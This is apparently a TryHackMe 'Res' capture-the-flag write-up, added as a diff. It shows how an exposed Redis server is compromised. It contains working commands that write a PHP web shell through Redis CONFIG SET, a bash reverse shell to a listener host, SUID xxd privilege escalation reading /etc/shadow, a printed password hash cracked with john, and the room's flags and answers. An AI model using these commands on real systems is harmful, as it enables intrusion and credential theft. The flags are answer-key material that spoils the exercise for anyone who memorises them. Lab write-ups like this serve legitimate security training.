@@ -1,0 +1,364 @@
+Res
+
+Hack into a vulnerable database server with an in-memory data-structure in this semi-guided challenge!
+
+https://tryhackme.com/room/res
+
+Easy / 30 min
+
+--------------------------
+
+10.10.188.213
+
+Task 1 - Resy Set Go
+
+Task 1-1 Ports Scan
+Scan the machine, how many ports are open?
+
+nmap -sS -sC -sV -p- 10.10.188.213
+
+PORT     STATE SERVICE VERSION
+80/tcp   open  http    Apache httpd 2.4.18 ((Ubuntu))
+|_http-server-header: Apache/2.4.18 (Ubuntu)
+|_http-title: Apache2 Ubuntu Default Page: It works
+6379/tcp open  redis   Redis key-value store 6.0.7
+
+Answer: 2 ports are open
+
+Task 1-2 Database Management Service
+What's is the database management system installed on the server?
+
+Answer: Redis
+
+
+Task 1-3 Database port
+What port is the database management system running on?
+
+Answer: 6379
+
+
+Task 1-4 Redis Version
+What's is the version of management system installed on the server?
+
+Answer: 6.0.7
+
+Task 1-5 Infiltrate
+Compromise the machine and locate user.txt
+
+redis-cli -h 10.10.188.213 -p 6379
+INFO
+
+# Server
+redis_version:6.0.7
+redis_git_sha1:00000000
+redis_git_dirty:0
+redis_build_id:5c906d046e45ec07
+redis_mode:standalone
+os:Linux 4.4.0-189-generic x86_64
+arch_bits:64
+multiplexing_api:epoll
+atomicvar_api:atomic-builtin
+gcc_version:5.4.0
+process_id:624
+run_id:4537c5543ca6077f3f156691acd69a8de0b9c3d7
+tcp_port:6379
+uptime_in_seconds:1438
+uptime_in_days:0
+hz:10
+configured_hz:10
+lru_clock:9757996
+executable:/home/vianka/redis-stable/src/redis-server
+config_file:/home/vianka/redis-stable/redis.conf
+io_threads_active:0
+
+# Clients
+connected_clients:1
+client_recent_max_input_buffer:2
+client_recent_max_output_buffer:0
+blocked_clients:0
+tracking_clients:0
+clients_in_timeout_table:0
+
+# Memory
+used_memory:588008
+used_memory_human:574.23K
+used_memory_rss:4820992
+used_memory_rss_human:4.60M
+used_memory_peak:588008
+used_memory_peak_human:574.23K
+used_memory_peak_perc:100.00%
+used_memory_overhead:541522
+used_memory_startup:524536
+used_memory_dataset:46486
+used_memory_dataset_perc:73.24%
+allocator_allocated:841472
+allocator_active:1159168
+allocator_resident:3395584
+total_system_memory:1038393344
+total_system_memory_human:990.29M
+used_memory_lua:37888
+used_memory_lua_human:37.00K
+used_memory_scripts:0
+used_memory_scripts_human:0B
+number_of_cached_scripts:0
+maxmemory:0
+maxmemory_human:0B
+maxmemory_policy:noeviction
+allocator_frag_ratio:1.38
+allocator_frag_bytes:317696
+allocator_rss_ratio:2.93
+allocator_rss_bytes:2236416
+rss_overhead_ratio:1.42
+rss_overhead_bytes:1425408
+mem_fragmentation_ratio:8.84
+mem_fragmentation_bytes:4275496
+mem_not_counted_for_evict:0
+mem_replication_backlog:0
+mem_clients_slaves:0
+mem_clients_normal:16986
+mem_aof_buffer:0
+mem_allocator:jemalloc-5.1.0
+active_defrag_running:0
+lazyfree_pending_objects:0
+
+# Persistence
+loading:0
+rdb_changes_since_last_save:0
+rdb_bgsave_in_progress:0
+rdb_last_save_time:1754587022
+rdb_last_bgsave_status:ok
+rdb_last_bgsave_time_sec:-1
+rdb_current_bgsave_time_sec:-1
+rdb_last_cow_size:0
+aof_enabled:0
+aof_rewrite_in_progress:0
+aof_rewrite_scheduled:0
+aof_last_rewrite_time_sec:-1
+aof_current_rewrite_time_sec:-1
+aof_last_bgrewrite_status:ok
+aof_last_write_status:ok
+aof_last_cow_size:0
+module_fork_in_progress:0
+module_fork_last_cow_size:0
+
+# Stats
+total_connections_received:7
+total_commands_processed:17
+instantaneous_ops_per_sec:0
+total_net_input_bytes:422
+total_net_output_bytes:37949
+instantaneous_input_kbps:0.00
+instantaneous_output_kbps:0.00
+rejected_connections:0
+sync_full:0
+sync_partial_ok:0
+sync_partial_err:0
+expired_keys:0
+expired_stale_perc:0.00
+expired_time_cap_reached_count:0
+expire_cycle_cpu_milliseconds:26
+evicted_keys:0
+keyspace_hits:0
+keyspace_misses:0
+pubsub_channels:0
+pubsub_patterns:0
+latest_fork_usec:0
+migrate_cached_sockets:0
+slave_expires_tracked_keys:0
+active_defrag_hits:0
+active_defrag_misses:0
+active_defrag_key_hits:0
+active_defrag_key_misses:0
+tracking_total_keys:0
+tracking_total_items:0
+tracking_total_prefixes:0
+unexpected_error_replies:0
+total_reads_processed:33
+total_writes_processed:23
+io_threaded_reads_processed:0
+io_threaded_writes_processed:0
+
+# Replication
+role:master
+connected_slaves:0
+master_replid:edde37d64b199fe13785628615f175079cec6306
+master_replid2:0000000000000000000000000000000000000000
+master_repl_offset:0
+second_repl_offset:-1
+repl_backlog_active:0
+repl_backlog_size:1048576
+repl_backlog_first_byte_offset:0
+repl_backlog_histlen:0
+
+# CPU
+used_cpu_sys:0.568000
+used_cpu_user:0.940000
+used_cpu_sys_children:0.000000
+used_cpu_user_children:0.000000
+
+# Modules
+
+# Cluster
+cluster_enabled:0
+
+CONFIG GET dir
+1) "dir"
+2) "/"
+
+
+CONFIG GET dbfilename
+1) "dbfilename"
+2) "dump.rdb"
+
+
+Checked for redis save write into user's SSH dir, but that didn't work, the .ssh directory doesn't exist under /home/vianka.
+
+Web shell using redis dbfilename save write
+
+redis-cli -h 10.10.188.213 -p 6379
+CONFIG SET dir /var/www/html
+CONFIG SET dbfilename shell.php
+FLUSHALL
+SET shell "<?php system($_GET['cmd']); ?>"
+SAVE
+
+Then `curl "http://10.10.188.213/shell.php?cmd=whoami"`, the response includes a key/value pair of shell and www-data
+
+We can try to set up reverse-shell
+
+Create a listener session
+
+`sudo rlwrap nc -lvnp 4444`
+
+Inject a shell session connector script via redis web shell key/value save
+
+redis-cli -h 10.10.188.213 -p 6379
+FLUSHALL
+CONFIG SET dir /var/www/html
+CONFIG SET dbfilename shell.php
+SET shell "<?php exec('/bin/bash -c \\'bash -i >& /dev/tcp/10.10.231.184/4444 0>&1\\''); ?>"
+SAVE
+
+Navigate to the 10.10.188.213/shell.php and boom, site hangs and We have a reverse shell!
+
+```
+www-data@ubuntu:/var/www/html$
+
+cat /home/vianka/user.txt
+thm{red1s_rce_w1thout_credent1als}
+
+cat /etc/passwd
+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-timesync:x:100:102:systemd Time Synchronization,,,:/run/systemd:/bin/false
+systemd-network:x:101:103:systemd Network Management,,,:/run/systemd/netif:/bin/false
+systemd-resolve:x:102:104:systemd Resolver,,,:/run/systemd/resolve:/bin/false
+systemd-bus-proxy:x:103:105:systemd Bus Proxy,,,:/run/systemd:/bin/false
+syslog:x:104:108::/home/syslog:/bin/false
+_apt:x:105:65534::/nonexistent:/bin/false
+messagebus:x:106:110::/var/run/dbus:/bin/false
+uuidd:x:107:111::/run/uuidd:/bin/false
+vianka:x:1000:1000:Res,,,:/home/vianka:/bin/bash
+
+
+find / -perm -u=s -type f 2>/dev/null
+/bin/ping
+/bin/fusermount
+/bin/mount
+/bin/su
+/bin/ping6
+/bin/umount
+/usr/bin/chfn
+/usr/bin/xxd
+/usr/bin/newgrp
+/usr/bin/sudo
+/usr/bin/passwd
+/usr/bin/gpasswd
+/usr/bin/chsh
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+/usr/lib/vmware-tools/bin32/vmware-user-suid-wrapper
+/usr/lib/vmware-tools/bin64/vmware-user-suid-wrapper
+```
+
+
+/bin/su and /usr/bin/sudo gave me a lot of trouble, together with somehow destroying version-related vulnerabilities. The /usr/bin/xxd appears on GTFOBins list and should be usable with SUID bit set to unrestrictedly access files. 
+
+This should do the trick:
+LFILE=file_to_read
+./xxd "$LFILE" | xxd -r
+
+Since we're looking for /root/root.txt
+
+LFILE=/root/root.txt
+./xxd "$LFILE" | xxd -r
+
+
+Answer: "thm{xxd_pr1v_escalat1on}"
+
+
+for the good measure, let's check /etc/shadow
+
+LFILE=/etc/shadow
+/usr/bin/xxd "$LFILE" | xxd -r
+
+root:!:18507:0:99999:7:::
+daemon:*:17953:0:99999:7:::
+bin:*:17953:0:99999:7:::
+sys:*:17953:0:99999:7:::
+sync:*:17953:0:99999:7:::
+games:*:17953:0:99999:7:::
+man:*:17953:0:99999:7:::
+lp:*:17953:0:99999:7:::
+mail:*:17953:0:99999:7:::
+news:*:17953:0:99999:7:::
+uucp:*:17953:0:99999:7:::
+proxy:*:17953:0:99999:7:::
+www-data:*:17953:0:99999:7:::
+backup:*:17953:0:99999:7:::
+list:*:17953:0:99999:7:::
+irc:*:17953:0:99999:7:::
+gnats:*:17953:0:99999:7:::
+nobody:*:17953:0:99999:7:::
+systemd-timesync:*:17953:0:99999:7:::
+systemd-network:*:17953:0:99999:7:::
+systemd-resolve:*:17953:0:99999:7:::
+systemd-bus-proxy:*:17953:0:99999:7:::
+syslog:*:17953:0:99999:7:::
+_apt:*:17953:0:99999:7:::
+messagebus:*:18506:0:99999:7:::
+uuidd:*:18506:0:99999:7:::
+vianka:$6$2p.tSTds$qWQfsXwXOAxGJUBuq2RFXqlKiql3jxlwEWZP6CWXm7kIbzR6WzlxHR.UHmi.hc1/TuUOUBo/jWQaQtGSXwvri0:18507:0:99999:7:::
+
+unshadow passwd shadow > unshadowed.txt
+
+john --wordlist=/usr/share/wordlists/rockyou.txt unshadowed.txt
+
+Warning: detected hash type "sha512crypt", but the string is also recognized as "sha512crypt-opencl"
+Use the "--format=sha512crypt-opencl" option to force loading these as that type instead
+Using default input encoding: UTF-8
+Loaded 1 password hash (sha512crypt, crypt(3) $6$ [SHA512 256/256 AVX2 4x])
+Cost 1 (iteration count) is 5000 for all loaded hashes
+Will run 2 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+beautiful1       (vianka)
+
+
+Answer: "beautiful1"
